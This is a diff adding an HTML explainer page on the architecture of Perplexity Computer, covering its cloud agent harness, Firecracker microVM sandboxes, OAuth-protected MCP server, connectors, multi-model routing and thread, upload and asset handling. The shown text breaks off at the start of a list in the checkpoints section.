@@ -1,0 +1,1177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<script>try{var d=document.documentElement,t=localStorage.getItem('theme');if(t)d.dataset.theme=t;if(localStorage.getItem('toc')==='hidden')d.dataset.toc='hidden';if(localStorage.getItem('width')==='wide')d.dataset.width='wide'}catch(e){}</script>
+<link rel="icon" href="../assets/favicon.svg" type="image/svg+xml">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>How Perplexity Computer Works: Cloud-Hosted Sandboxes, Multi-Model Orchestration and Connectors</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Outfit:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+/* VOICE: plain and evidence-first; diagrams carry the mental model; every factual claim cites a numbered reference
+   LAYOUT: hero, short answer (4-layer map), cloud harness & async threads, SPACE Firecracker microVMs, zero-trust networking & credential injection, multi-model orchestration & effort levels, Code Mode & Agent API sandbox, connectors/MCP/skills, Computer MCP bridge & enterprise governance, live probes, learn more, references */
+:root{color-scheme:light dark;--bg:light-dark(#ffffff,#0b1726);--ink:light-dark(#10223a,#e6eef7);--mute:light-dark(#4a5d75,#9fb3c8);--sky:#4fb3e8;--skyd:light-dark(#e3f3fc,#12304a);--or:#ff7a1a;--card:light-dark(#f4f8fb,#102238);--line:light-dark(#d5e1ec,#22405e)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16.5px/1.6 Inter,system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-family:Outfit,Inter,sans-serif;line-height:1.1;text-wrap:balance;margin:0 0 .4em}
+h2{font-size:clamp(26px,3.4vw,36px)}h3{font-size:20px;margin-top:1.25em}
+a{color:inherit}
+.ref{font-size:.8em;text-decoration:none;color:var(--mute);white-space:nowrap}
+.ref:hover,.ref:focus-visible{text-decoration:underline}
+.band{padding:clamp(28px,4vw,64px) max(5vw,16px)}.wrap{max-width:var(--read-width,none);margin:0 auto}
+.alt{background:var(--skyd)}
+
+code{font-family:"JetBrains Mono",ui-monospace,monospace;font-size:.9em;background:var(--skyd);padding:1px 6px;border-radius:5px;overflow-wrap:anywhere}
+.alt code{background:var(--bg)}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+html{scroll-padding-top:72px}
+
+.hero{background:var(--sky);color:#10223a}
+.hero h1{font-size:clamp(34px,4.6vw,52px);max-width:19ch}
+.hero p{font-size:17.5px}
+.hero code{background:#e3f3fc;color:#10223a}
+.hero .ref{color:#10223a}
+.hero .wrap{display:grid;grid-template-columns:minmax(0,5.2fr) minmax(0,5.8fr);gap:clamp(20px,4vw,52px);align-items:center}
+.hero svg{width:100%;height:auto;display:block}
+.hero figcaption{font-size:13.5px;margin-top:6px}
+@media(max-width:860px){.hero .wrap{grid-template-columns:minmax(0,1fr)}}
+
+.diag{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;margin:20px 0 8px}
+.alt .diag{background:var(--bg)}
+.bar{display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap;margin-bottom:8px}
+.bar b{font-family:Outfit;font-size:15px}
+.mm{overflow-x:auto;text-align:center;min-height:120px}.mm svg{max-width:100%;height:auto}
+pre.mermaid{font-size:12px;color:var(--mute);text-align:left;white-space:pre-wrap}
+.cap{font-size:14.5px;color:var(--mute);margin:6px 2px 0}
+.btn{font:500 13.5px Inter,sans-serif;color:var(--ink);background:var(--bg);border:1px solid var(--line);border-radius:99px;padding:0 14px;min-height:36px;cursor:pointer}
+.btn:focus-visible{outline:2px solid var(--or);outline-offset:2px}
+
+.card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px 20px}
+.alt .card{background:var(--bg)}
+.card h3{margin-top:0}
+.tag{display:inline-block;font:600 12.5px Inter;padding:2px 10px;border-radius:99px;background:var(--skyd);margin-bottom:8px}
+.alt .tag{background:var(--card)}
+.tag.rec{background:var(--or);color:#10223a}
+.sh{position:relative;background:#10223a;color:#e6eef7;border-radius:10px;margin:10px 0;padding:12px 14px;padding-right:76px}
+.sh pre{margin:0;font:14px/1.55 "JetBrains Mono",ui-monospace,monospace;white-space:pre-wrap;overflow-wrap:anywhere}
+.sh .c{color:#9fb3c8}
+.sh button{position:absolute;top:8px;right:8px;font:500 12.5px Inter;color:#10223a;background:#e3f3fc;border:0;border-radius:99px;padding:0 12px;min-height:30px;cursor:pointer}
+.sh button:focus-visible{outline:2px solid var(--or);outline-offset:2px}
+.out{background:var(--card);border:1px dashed var(--line);border-radius:10px;padding:10px 14px;font:13.5px/1.5 "JetBrains Mono",ui-monospace,monospace;white-space:pre-wrap;overflow-x:auto;color:var(--ink)}
+.alt .out{background:var(--bg)}
+.callout{border-left:4px solid var(--or);background:var(--card);padding:14px 18px;border-radius:0 12px 12px 0;margin:18px 0}
+.alt .callout{background:var(--bg)}
+
+.links{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:14px;margin-top:16px;list-style:none;padding:0}
+.links li{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 16px;max-width:none}
+.alt .links li{background:var(--bg)}
+.links a{font-weight:600}.links span{display:block;font-size:14.5px;color:var(--mute)}
+.refs{font-size:14.5px;padding-left:2.2em}.refs li{max-width:none;margin:4px 0;overflow-wrap:anywhere}
+.refs li:target{background:var(--skyd);border-radius:6px}
+footer{font-size:14px;color:var(--mute)}
+
+.cmp{width:100%;border-collapse:collapse;margin-top:16px;font-size:15px}
+.cmp th,.cmp td{text-align:left;vertical-align:top;padding:12px 10px;border-bottom:1px solid var(--line)}
+.cmp th{font-family:Outfit;font-size:14px;color:var(--mute);font-weight:600}
+.cmp td:first-child{font-weight:600;width:22%}
+@media(max-width:760px){.cmp thead{display:none}.cmp tr{display:block;border-bottom:2px solid var(--line);padding:8px 0}.cmp td{display:block;width:auto!important;border:0;padding:4px 0}.cmp td[data-h]::before{content:attr(data-h) ": ";font-weight:600;color:var(--mute)}}
+.two{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:18px;margin-top:18px}
+.three{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:16px;margin-top:18px}
+.svgbox{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;margin:20px 0 8px}
+.alt .svgbox{background:var(--bg)}
+.svgbox svg{width:100%;height:auto;display:block}
+</style>
+</head>
+<body>
+<!-- site:top --><link rel="stylesheet" href="../assets/explainer-chrome.css"><div class="xb" data-root="../"><div class="xb-in">
+<button class="xb-btn xtoc-open" type="button" aria-controls="xtoc" aria-expanded="false" aria-label="Contents"><span class="i-open"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M4 6h16M4 12h16M4 18h16"/></svg></span><span class="i-close"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M6 6l12 12M18 6 6 18"/></svg></span></button>
+<a class="xb-brand" href="../"><img src="../assets/favicon.svg" alt="" width="24" height="24"><span>Visual Explainers</span></a>
+<div class="xb-tools"><div class="xs" role="search"><label class="xs-box"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="m16 16 4.5 4.5"/></svg><input type="search" placeholder="Search" aria-label="Search explainers" autocomplete="off"><kbd>/</kbd></label><div class="xs-res" hidden></div></div>
+<button class="xb-btn width-toggle" type="button" aria-label="Use wide layout" aria-pressed="false"><svg class="i-widen" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M3 12h18M7 8l-4 4 4 4M17 8l4 4-4 4"/></svg><svg class="i-narrow" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M3 12h7M14 12h7M7 8l4 4-4 4M17 8l-4 4 4 4"/></svg></button>
+<button class="xb-btn theme-toggle" type="button" data-reload aria-label="Toggle dark mode"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="8"/><path d="M12 4a8 8 0 0 0 0 16z" fill="currentColor"/></svg></button></div>
+</div></div><div class="xbc"><nav class="xb-bc" aria-label="Breadcrumb"><a href="../topics/ai/">AI</a><i aria-hidden="true">›</i><a href="../topics/ai/agent-harnesses/">Agent harnesses</a><i aria-hidden="true">›</i><a href="../topics/ai/agent-harnesses/perplexity/">Perplexity</a><i aria-hidden="true">›</i><span aria-current="page">How Perplexity Computer works: cloud-hosted sandboxes, multi-model orchestration and connectors</span></nav></div><nav class="xtoc" id="xtoc" aria-label="On this page"><div class="xtoc-head"><a class="xtoc-title" href="#">How Perplexity Computer works: cloud-hosted sandboxes, multi-model orchestration and connectors</a><button class="xtoc-close" type="button" aria-controls="xtoc" aria-label="Close contents"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M6 6l12 12M18 6 6 18"/></svg></button></div><ol><li><a href="#short-answer">The short answer: four layers that work together</a></li><li><a href="#cloud-harness">Inside Perplexity Computer: threads, cloud browser, and durable assets</a></li><li><a href="#space-sandboxes">Cloud-hosted sandboxes: Firecracker microVMs and the SPACE architecture</a></li><li><a href="#network-egress">Zero-trust sandbox networking, TLS interception, and credential injection</a></li><li><a href="#multi-model">Multi-model orchestration: modes, two-level routing, and effort levels</a></li><li><a href="#code-mode-and-sandbox-api">Code Mode &amp;amp; the Agent API Sandbox: collapsing the tool-call loop</a></li><li><a href="#connectors-mcp-skills">Connectors, remote MCP, and progressive-disclosure Skills</a></li><li><a href="#mcp-bridge-governance">Calling Computer over MCP, OAuth 2.1, and enterprise governance</a></li><li><a href="#live-checks">What we verified live—and what stayed docs-only</a></li><li><a href="#learn-more">Learn more</a></li><li><a href="#references">References</a></li></ol></nav><button class="xtop" type="button">Back to top</button><!-- /site:top -->
+
+<header class="band hero">
+ <div class="wrap">
+  <div>
+   <h1>How Perplexity Computer works</h1>
+   <p>Most coding agents—Claude Code, Kiro, Google Antigravity—run as local harnesses on your workstation and borrow your shell, files, and credentials. <b>Perplexity Computer</b> flips that architecture inside out: it is a <b>cloud-hosted agent harness</b> that runs asynchronous, multi-step tasks in isolated Linux VMs and a cloud browser, authenticates to 400+ external services through managed OAuth connectors, and delivers versioned files or live websites back to your thread <a class="ref" href="#ref-1">[1]</a>.</p>
+   <p>Underneath that product sits a modular engineering stack Perplexity exposes in pieces: the open-source <b>SPACE</b> Firecracker microVM platform <a class="ref" href="#ref-3">[3]</a> <a class="ref" href="#ref-4">[4]</a>, two-level multi-model routing and effort-level orchestration across Anthropic, OpenAI, Google, xAI, and open-weight models <a class="ref" href="#ref-11">[11]</a> <a class="ref" href="#ref-12">[12]</a> <a class="ref" href="#ref-14">[14]</a>, <b>Code Mode</b> programmatic tool calling <a class="ref" href="#ref-17">[17]</a>, and an OAuth 2.1 <b>Computer MCP Server</b> that lets external agents delegate whole workflows to Computer <a class="ref" href="#ref-1">[1]</a>.</p>
+  </div>
+  <figure style="margin:0">
+   <svg viewBox="0 0 500 374" role="img" aria-label="End-to-end architecture diagram of Perplexity Computer. Top row shows two entry points: Perplexity Web App (threads, Projects, Brain, approvals) and External MCP Clients (Claude Code, Codex, Gemini CLI, VS Code, Windsurf, Claude Desktop) connecting via Streamable HTTP and OAuth 2.1 with PKCE S256 to /rest/computer/mcp. Both feed into the Perplexity Cloud Harness core containing three subsystems: Multi-model orchestration (modes, models, effort levels, perplexity/auto routing, Code Mode), Cloud sandboxes and browser (SPACE Firecracker microVMs, persistent Linux workspace, cloud browser, S3 artifacts), and 400+ Connectors and Skills (OAuth connectors, custom remote MCP, progressive SKILL.md bundles). Bottom row shows isolated execution targets on the left (Firecracker microVMs + Net-gateway TLS proxy + externalized credentials) and Multi-provider LLM deployments on the right (OpenAI, Anthropic, Google, xAI, open-weight).">
+    <defs>
+     <marker id="ah-dk" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="#10223a"/></marker>
+    </defs>
+    <g font-family="Inter" font-size="11.5" text-anchor="middle">
+     <!-- Top row: entry points -->
+     <rect x="8" y="8" width="218" height="58" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.8"/>
+     <text x="117" y="30" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Perplexity Web App</text>
+     <text x="117" y="48" fill="#10223a" font-size="10.5">Threads · Projects · Approvals</text>
+
+     <rect x="240" y="8" width="252" height="58" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.8"/>
+     <text x="366" y="30" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">External MCP Clients &amp; APIs</text>
+     <text x="366" y="48" fill="#10223a" font-size="10.2">OAuth 2.1 (/rest/computer/mcp) · /v1/agent</text>
+
+     <!-- Arrows down into cloud harness -->
+     <path d="M117 66 V94" stroke="#10223a" stroke-width="1.8" marker-end="url(#ah-dk)"/>
+     <path d="M366 66 V94" stroke="#10223a" stroke-width="1.8" marker-end="url(#ah-dk)"/>
+
+     <!-- Central Cloud Harness -->
+     <rect x="8" y="100" width="484" height="172" rx="16" fill="#10223a"/>
+     <text x="24" y="125" fill="#ffffff" text-anchor="start" font-family="Outfit" font-weight="700" font-size="15.5">Perplexity cloud agent harness</text>
+     <text x="476" y="125" fill="#9fb3c8" text-anchor="end" font-size="11">async threads · checkpoints · assets</text>
+
+     <!-- Three internal subsystem cards -->
+     <rect x="22" y="140" width="146" height="56" rx="8" fill="#4fb3e8"/>
+     <text x="95" y="160" fill="#10223a" font-weight="700" font-size="11.5">Multi-model router</text>
+     <text x="95" y="176" fill="#10223a" font-size="10">Modes · Effort levels</text>
+     <text x="95" y="189" fill="#10223a" font-size="10">perplexity/auto · fallback</text>
+
+     <rect x="177" y="140" width="146" height="56" rx="8" fill="#e3f3fc"/>
+     <text x="250" y="160" fill="#10223a" font-weight="700" font-size="11.5">Execution runtime</text>
+     <text x="250" y="176" fill="#10223a" font-size="10">Linux VM · Cloud browser</text>
+     <text x="250" y="189" fill="#10223a" font-size="10">Code Mode (JS programs)</text>
+
+     <rect x="332" y="140" width="146" height="56" rx="8" fill="#e3f3fc"/>
+     <text x="405" y="160" fill="#10223a" font-weight="700" font-size="11.5">Connectors &amp; Skills</text>
+     <text x="405" y="176" fill="#10223a" font-size="10">400+ OAuth · Remote MCP</text>
+     <text x="405" y="189" fill="#10223a" font-size="10">SKILL.md (lazy load)</text>
+
+     <!-- Durable state strip -->
+     <rect x="22" y="206" width="456" height="52" rx="8" fill="#12304a" stroke="#4fb3e8" stroke-width="1.2"/>
+     <text x="250" y="226" fill="#ffffff" font-weight="700" font-size="11.5">Durable state, storage &amp; human-in-the-loop checkpoints</text>
+     <text x="250" y="244" fill="#e6eef7" font-size="10.3">S3 uploads · Versioned assets · Project Brain · Human checkpoints</text>
+
+     <!-- Bottom arrows -->
+     <path d="M132 272 V304" stroke="#10223a" stroke-width="1.8" marker-end="url(#ah-dk)"/>
+     <text x="140" y="292" fill="#10223a" text-anchor="start" font-size="10.5">isolated code &amp; OAuth</text>
+     <path d="M352 272 V304" stroke="#10223a" stroke-width="1.8" marker-end="url(#ah-dk)"/>
+     <path d="M402 306 V274" stroke="#10223a" stroke-width="1.8" marker-end="url(#ah-dk)"/>
+     <text x="344" y="292" fill="#10223a" text-anchor="end" font-size="10.5">prompt</text>
+     <text x="410" y="292" fill="#10223a" text-anchor="start" font-size="10.5">tool calls</text>
+
+     <!-- Bottom boxes -->
+     <rect x="8" y="310" width="234" height="56" rx="10" fill="#ffffff" stroke="#10223a" stroke-width="1.8"/>
+     <text x="125" y="332" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">SPACE microVMs &amp; SaaS</text>
+     <text x="125" y="350" fill="#10223a" font-size="10.5">Firecracker · Net-gateway · External creds</text>
+
+     <rect x="258" y="310" width="234" height="56" rx="10" fill="#ff7a1a"/>
+     <text x="375" y="332" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Multi-provider models</text>
+     <text x="375" y="350" fill="#10223a" font-size="10.5">Anthropic · OpenAI · Google · xAI · Open</text>
+    </g>
+   </svg>
+   <figcaption>Sources: <a class="ref" href="#ref-1">[1]</a>, <a class="ref" href="#ref-3">[3]</a>, <a class="ref" href="#ref-4">[4]</a>, <a class="ref" href="#ref-11">[11]</a>, <a class="ref" href="#ref-17">[17]</a>, <a class="ref" href="#ref-19">[19]</a>, <a class="ref" href="#ref-21">[21]</a>. Perplexity separates the asynchronous cloud harness from both your local machine and any single LLM provider.</figcaption>
+  </figure>
+ </div>
+</header>
+
+<section class="band" id="short-answer"><div class="wrap">
+ <h2>The short answer: four layers that work together</h2>
+ <p>Reading about Perplexity's agent stack can feel confusing because four distinct layers share one ecosystem: the hosted digital worker (<b>Perplexity Computer</b>), its remote MCP gateway (<b>Computer MCP Server</b>), Perplexity's programmable developer APIs (<b>Agent API</b> and <b>Orchestrator API</b>), and the open-source microVM engine Perplexity published (<b>SPACE</b>) <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-2">[2]</a> <a class="ref" href="#ref-3">[3]</a>. Knowing where each boundary sits explains how cloud sandboxes, multi-model routing, and connectors fit together without conflating consumer UI features with API contracts.</p>
+
+ <table class="cmp">
+  <thead><tr><th>Layer</th><th>What it is</th><th>Auth &amp; billing</th><th>Primary primitives</th></tr></thead>
+  <tbody>
+   <tr><td><b>1. Perplexity Computer</b></td><td data-h="What it is">Hosted asynchronous general-purpose AI worker on <code>perplexity.ai/computer</code> <a class="ref" href="#ref-1">[1]</a></td><td data-h="Auth &amp; billing">Perplexity account credits (personal balance or org seat + shared pool) <a class="ref" href="#ref-1">[1]</a></td><td data-h="Primary primitives">Persistent threads, Projects &amp; Project Brain, cloud browser, interactive Linux VM, 400+ OAuth connectors, published websites &amp; versioned assets <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><b>2. Computer MCP Server</b></td><td data-h="What it is">Remote Streamable HTTP MCP gateway at <code>/rest/computer/mcp</code> exposing Computer to external harnesses <a class="ref" href="#ref-1">[1]</a></td><td data-h="Auth &amp; billing">OAuth 2.1 + <code>S256</code> PKCE + DCR (scope <code>asi:query</code>); API keys rejected; bills Computer credits <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-25">[25]</a></td><td data-h="Primary primitives"><code>call_perplexity_computer</code>, <code>read_thread</code>, MCP Tasks (<code>io.modelcontextprotocol/tasks</code>), interactive checkpoints, presigned S3 uploads, <code>usage_get</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><b>3. Agent &amp; Orchestrator APIs</b></td><td data-h="What it is">Programmable HTTP APIs on <code>api.perplexity.ai</code> for building your own multi-model agents <a class="ref" href="#ref-2">[2]</a></td><td data-h="Auth &amp; billing"><code>PERPLEXITY_API_KEY</code> bearer token; pay-as-you-go per token + per tool / sandbox block <a class="ref" href="#ref-12">[12]</a> <a class="ref" href="#ref-22">[22]</a></td><td data-h="Primary primitives"><code>perplexity/auto</code> routing, 6 effort levels, saved Profiles, Code Mode JS programs, <code>sandbox</code> container, Project Connectors, remote MCP, <code>SKILL.md</code> bundles <a class="ref" href="#ref-11">[11]</a> <a class="ref" href="#ref-14">[14]</a> <a class="ref" href="#ref-17">[17]</a> <a class="ref" href="#ref-19">[19]</a> <a class="ref" href="#ref-21">[21]</a></td></tr>
+   <tr><td><b>4. SPACE (open source)</b></td><td data-h="What it is">Rust-based Firecracker microVM sandbox platform (Apache 2.0) on GitHub <a class="ref" href="#ref-3">[3]</a> <a class="ref" href="#ref-4">[4]</a></td><td data-h="Auth &amp; billing">Self-hosted; separate management bearer tokens vs. data-plane attachment tokens <a class="ref" href="#ref-4">[4]</a> <a class="ref" href="#ref-7">[7]</a></td><td data-h="Primary primitives">Firecracker microVMs, btrfs CoW templates, warm pools &amp; base snapshots, suspend/restore snapshots, <code>NetworkPolicyV1</code>, TLS interception &amp; credential injection <a class="ref" href="#ref-4">[4]</a> <a class="ref" href="#ref-5">[5]</a> <a class="ref" href="#ref-6">[6]</a> <a class="ref" href="#ref-9">[9]</a></td></tr>
+  </tbody>
+ </table>
+
+ <div class="callout"><b>Scope &amp; what we checked live.</b> On 6 December 2026 we ran live unauthenticated HTTP probes against <code>https://www.perplexity.ai/rest/computer/mcp</code> and its two <code>.well-known</code> OAuth discovery documents (RFC 9728 Protected Resource Metadata and RFC 8414 Authorization Server Metadata), confirming the live <code>401</code> challenge, <code>asi:query</code> scope, <code>S256</code> PKCE, Dynamic Client Registration endpoint, and RFC 9207 <code>iss</code> support <a class="ref" href="#ref-25">[25]</a>. All interactive Perplexity Computer behavior, credit-billed workflows, Agent/Orchestrator API details, and SPACE microVM internals come directly from Perplexity's official documentation (<code>docs.perplexity.ai</code>) and the open-source <code>perplexityai/SPACE</code> repository; no Perplexity account or paid API calls were executed during this audit <a class="ref" href="#ref-25">[25]</a>.</div>
+</div></section>
+
+<section class="band alt" id="cloud-harness"><div class="wrap">
+ <h2>Inside Perplexity Computer: threads, cloud browser, and durable assets</h2>
+ <p>Where a local coding agent binds its lifetime to your terminal window, Perplexity Computer treats every conversation as a <b>server-side, asynchronous thread</b> identified by a UUID (<code>thread_id</code>) <a class="ref" href="#ref-1">[1]</a>. A task can browse JavaScript-heavy or login-gated pages in a cloud browser, execute Python, Node.js, <code>ffmpeg</code>, and Unix shell tools inside a persistent Linux VM workspace, pause for human input or OAuth sign-in, sleep until a scheduled wake time, and continue running even after your client disconnects <a class="ref" href="#ref-1">[1]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 340" role="img" aria-label="Diagram of Perplexity Computer's cloud workspace, file upload bypass, and durable asset pipeline. Left column shows three conversation isolation scopes: Standard Thread (saved history, personal memory, thread_id continuity), Project Conversation (bound via project_uuid with private or project visibility, shared instructions, files, connected context, Project Brain, and reader/writer/editor/owner RBAC), and Incognito Conversation (incognito: true, no memory read or write, cannot publish websites, 24-hour hard expiry, fails cleanly with error rather than falling back to saved history). Center column shows the Direct-to-S3 attachment bypass (create_attachment_upload returns presigned POST envelope; client uploads up to 200 MB paid or 25 MB free directly to S3 for 204 No Content without touching the MCP worker; passes attachment_urls to Computer) feeding into the Cloud Execution Runtime (cloud browser for login-gated/JS pages and parallel batching, plus Linux VM with persistent workspace). Right column shows Durable Assets (list_thread_assets tracks version lineage via root_asset_id and parent_asset_id, create_asset_download mints 1-hour file URLs and 24-hour hosted site previews, and create_linked_asset_download resolves shared /computer/a/<id> permalinks).">
+   <defs>
+    <marker id="ah-c" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="currentColor"/></marker>
+   </defs>
+   <g font-family="Inter" font-size="11.5">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Perplexity Computer: scopes, S3 upload bypass, runtime, and durable asset lineage</text>
+
+    <!-- Left column: Scopes -->
+    <rect x="0" y="36" width="224" height="90" rx="11" fill="#10223a"/>
+    <text x="14" y="57" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13">Standard thread</text>
+    <text x="14" y="76" fill="#e6eef7" font-size="10.8">• Saved in thread history</text>
+    <text x="14" y="92" fill="#e6eef7" font-size="10.8">• Follow-ups pass thread_id</text>
+    <text x="14" y="108" fill="#4fb3e8" font-size="10.5">• Reads &amp; updates memory</text>
+
+    <rect x="0" y="136" width="224" height="96" rx="11" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="14" y="157" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Project conversation</text>
+    <text x="14" y="175" fill="#10223a" font-size="10.8">• Bound at start: project_uuid</text>
+    <text x="14" y="191" fill="#10223a" font-size="10.8">• Uses instructions &amp; Project Brain</text>
+    <text x="14" y="207" fill="#10223a" font-size="10.8">• Visibility: private or project</text>
+    <text x="14" y="222" fill="#10223a" font-size="10.2" font-weight="600">• Role: reader / writer / editor / owner</text>
+
+    <rect x="0" y="242" width="224" height="90" rx="11" fill="#ff7a1a"/>
+    <text x="14" y="263" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Incognito (incognito: true)</text>
+    <text x="14" y="281" fill="#10223a" font-size="10.8">• No memory read/write; no site publish</text>
+    <text x="14" y="297" fill="#10223a" font-size="10.8">• Expires 24h after start (hard cutoff)</text>
+    <text x="14" y="313" fill="#10223a" font-size="10.5" font-weight="600">• No silent fallback to saved thread</text>
+
+    <!-- Middle column: Upload bypass + Runtime -->
+    <rect x="252" y="36" width="256" height="122" rx="11" fill="#ffffff" stroke="#10223a" stroke-width="1.6"/>
+    <text x="266" y="57" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Direct-to-S3 file upload bypass</text>
+    <text x="266" y="76" fill="#10223a" font-size="10.8">1. create_attachment_upload(name, mime, bytes)</text>
+    <text x="266" y="92" fill="#10223a" font-size="10.8">2. Unauth multipart POST directly to S3 → 204</text>
+    <text x="266" y="108" fill="#10223a" font-size="10.8">3. Pass attachment_urls[] to Computer task</text>
+    <rect x="264" y="118" width="232" height="28" rx="6" fill="#e3f3fc"/>
+    <text x="380" y="136" fill="#10223a" text-anchor="middle" font-size="10.5" font-weight="600">200 MB paid · 25 MB Free · skips MCP worker</text>
+
+    <rect x="252" y="172" width="256" height="160" rx="11" fill="#10223a"/>
+    <text x="266" y="194" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13.5">Cloud execution runtime</text>
+    <rect x="266" y="206" width="228" height="52" rx="8" fill="#4fb3e8"/>
+    <text x="278" y="224" fill="#10223a" font-weight="700" font-size="11.5">Full cloud browser</text>
+    <text x="278" y="240" fill="#10223a" font-size="10.3">Click/forms · JS rendering · login-gated</text>
+    <text x="278" y="252" fill="#10223a" font-size="10.3">Screenshots · dozens of URLs in parallel</text>
+
+    <rect x="266" y="268" width="228" height="52" rx="8" fill="#e3f3fc"/>
+    <text x="278" y="286" fill="#10223a" font-weight="700" font-size="11.5">Interactive Linux VM workspace</text>
+    <text x="278" y="302" fill="#10223a" font-size="10.3">Python · Node.js · ffmpeg · Unix tools</text>
+    <text x="278" y="314" fill="#10223a" font-size="10.3">Persistent directory across session turns</text>
+
+    <!-- Right column: Durable Assets & Credits -->
+    <rect x="536" y="36" width="244" height="178" rx="11" fill="#10223a"/>
+    <text x="550" y="58" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13">Durable asset &amp; version graph</text>
+    <text x="550" y="78" fill="#e6eef7" font-size="10.8">• list_thread_assets (paginated)</text>
+    <text x="550" y="95" fill="#4fb3e8" font-family="JetBrains Mono,monospace" font-size="10.2">root_asset_id → parent_asset_id</text>
+    <text x="550" y="112" fill="#e6eef7" font-size="10.5">Tracks edits to the same output file</text>
+    <rect x="548" y="124" width="220" height="36" rx="7" fill="#e3f3fc"/>
+    <text x="558" y="140" fill="#10223a" font-weight="700" font-size="10.5">File download URL: up to 1 hour</text>
+    <text x="558" y="153" fill="#10223a" font-size="10">Refresh via create_asset_download</text>
+    <rect x="548" y="168" width="220" height="36" rx="7" fill="#4fb3e8"/>
+    <text x="558" y="184" fill="#10223a" font-weight="700" font-size="10.5">Hosted website preview: 24 hours</text>
+    <text x="558" y="197" fill="#10223a" font-size="10">Live public URL in published_url</text>
+
+    <rect x="536" y="226" width="244" height="106" rx="11" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="550" y="247" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Usage &amp; credit accounting</text>
+    <text x="550" y="266" fill="#10223a" font-size="10.8">• usage_get (read-only, 0 credits)</text>
+    <text x="550" y="283" fill="#10223a" font-size="10.8">• included.percent_used + resets_at</text>
+    <text x="550" y="300" fill="#10223a" font-size="10.8">• Personal credits OR org seat +</text>
+    <text x="558" y="315" fill="#10223a" font-size="10.8">shared pool (pool_cap, pool_depleted)</text>
+
+    <!-- Connector arrows -->
+    <path d="M224 81 H250" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+    <path d="M224 184 H250" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+    <path d="M224 286 H250" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+    <path d="M380 158 V170" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+    <path d="M508 214 H534" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+    <path d="M508 279 H534" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-c)"/>
+   </g>
+  </svg>
+  <figcaption class="cap">Source: Perplexity Computer MCP Server documentation <a class="ref" href="#ref-1">[1]</a>. Three design choices stand out: file binaries bypass the MCP worker via presigned S3 POSTs, incognito refuses silent fallback to saved threads, and generated artifacts carry explicit parent-version lineage.</figcaption>
+ </figure>
+
+ <h3>Why asynchronous checkpoints matter more than streaming tokens</h3>
+ <p>A cloud worker that browses twenty pages, compiles a Python chart, and prepares to send an email cannot rely on a single synchronous HTTP stream. Instead, Perplexity Computer models long runs as a state machine with five statuses—<code>working</code>, <code>input_required</code>, <code>completed</code>, <code>failed</code>, and <code>cancelled</code>—paired with explicit interactive checkpoints <a class="ref" href="#ref-1">[1]</a>:</p>
+ <ul>
